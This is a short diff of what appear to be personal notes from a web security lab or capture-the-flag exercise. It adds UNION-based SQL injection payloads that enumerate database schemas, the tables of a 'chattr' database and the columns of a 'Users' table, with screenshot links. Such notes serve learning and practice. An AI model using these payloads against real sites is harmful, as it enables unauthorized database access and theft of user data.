@@ -8,3 +8,5 @@ cn') union select 1,2,schema_name,4 from information_schema.schemata-- -
 cn') union select 1,2,table_name,table_schema from information_schema.tables where table_schema='chattr'-- -
 
 <img width="1408" height="380" alt="image" src="https://github.com/user-attachments/assets/c37f51dc-68a5-4604-9d2d-05b4c9cdde65" />
+cn') union select 1,2,column_name,table_name from information_schema.columns where table_name='Users'-- -
+<img width="1362" height="563" alt="image" src="https://github.com/user-attachments/assets/de388fea-fce6-4830-be8d-7e8eb31d0a17" />
